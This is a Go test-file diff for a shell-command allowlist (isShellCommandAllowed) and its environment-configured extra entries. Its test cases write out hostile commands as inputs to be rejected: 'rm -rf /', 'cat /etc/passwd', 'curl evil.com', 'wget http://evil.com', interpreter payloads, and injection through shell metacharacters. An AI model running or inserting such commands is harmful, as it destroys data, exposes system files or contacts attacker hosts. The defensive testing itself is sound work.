@@ -7,6 +7,7 @@ import (
 	"net/http"
 	"net/http/httptest"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -1012,5 +1013,113 @@ func TestWebCredentialSummaryForDeepSeekEnv(t *testing.T) {
 	}
 	if strings.Contains(fmt.Sprintf("%#v", got), "test") {
 		t.Fatalf("credential summary leaked key: %#v", got)
+	}
+}
+
+func TestIsShellCommandAllowed(t *testing.T) {
+	tests := []struct {
+		cmd      string
+		expected bool
+	}{
+		// 精确匹配：合法命令
+		{"git status", true},
+		{"git log --oneline -5", true},
+		{"git diff HEAD~1", true},
+		{"go test ./...", true},
+		{"npm run build", true},
+		{"python script.py", true},
+		{"ls -la", true},
+		{"echo hello", true},
+		{"make", true},
+		{"pwd", true},
+
+		// 注入攻击：shell 元字符拼接
+		{"git log; rm -rf /", false},
+		{"git status|cat /etc/passwd", false},
+		{"echo hello&&rm -rf /", false},
+		{"ls -la$(whoami)", false},
+		{"pwd`id`", false},
+		{"cat file>output", false},
+		{"find . ; rm -rf /", false},
+		{"go test || echo pwned", false},
+
+		// 不在白名单中的命令
+		{"rm -rf /", false},
+		{"curl evil.com", false},
+		{"wget http://evil.com", false},
+		{"bash -c 'rm -rf /'", false},
+
+		// 解释器代码执行参数（绕过防护）
+		{"python -c 'import os; os.system(\"rm -rf /\")'", false},
+		{"python3 -c 'print(1)'", false},
+		{"node -e 'require(\"child_process\").exec(\"rm -rf /\")'", false},
+		{"node --eval 'process.exit(1)'", false},
+		{"python --exec 'code'", false},
+		{"python --command 'code'", false},
+
+		// 合法的解释器脚本执行
+		{"python script.py", true},
+		{"python3 main.py --verbose", true},
+		{"node server.js", true},
+
+		// 前缀不匹配（部分匹配不算）
+		{"gitk", false},
+		{"gotest", false},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.cmd, func(t *testing.T) {
+			got := isShellCommandAllowed(tt.cmd)
+			if got != tt.expected {
+				t.Errorf("isShellCommandAllowed(%q) = %v, want %v", tt.cmd, got, tt.expected)
+			}
+		})
+	}
+}
+
+func TestIsShellCommandAllowedExtraEnv(t *testing.T) {
+	// 直接设置缓存，绕过 sync.Once
+	shellExtraAllowed = []string{"docker", "kubectl"}
+
+	tests := []struct {
+		cmd      string
+		expected bool
+	}{
+		{"docker ps", true},
+		{"kubectl get pods", true},
+		{"docker; rm -rf /", false},
+		{"kubectl get pods|cat /etc/passwd", false},
+		// 原有白名单仍然生效
+		{"git status", true},
+		{"git log; rm -rf /", false},
+		// 空白条目被跳过
+		{"unknown_cmd", false},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.cmd, func(t *testing.T) {
+			got := isShellCommandAllowed(tt.cmd)
+			if got != tt.expected {
+				t.Errorf("isShellCommandAllowed(%q) = %v, want %v", tt.cmd, got, tt.expected)
+			}
+		})
+	}
+}
+
+func TestLoadShellExtraRejectsMetaChars(t *testing.T) {
+	// 重置全局状态
+	shellExtraAllowed = nil
+	shellExtraOnce = sync.Once{}
+
+	t.Setenv("ALARIC_SHELL_ALLOW_EXTRA", "docker, curl evil.com, kubectl;rm, ls")
+
+	loadShellExtra()
+
+	// "curl evil.com" 不含元字符，通过格式校验；"kubectl;rm" 含分号，被拒绝
+	if len(shellExtraAllowed) != 3 {
+		t.Fatalf("expected 3 valid entries, got %d: %v", len(shellExtraAllowed), shellExtraAllowed)
+	}
+	if shellExtraAllowed[0] != "docker" || shellExtraAllowed[1] != "curl evil.com" || shellExtraAllowed[2] != "ls" {
+		t.Fatalf("unexpected entries: %v", shellExtraAllowed)
 	}
 }
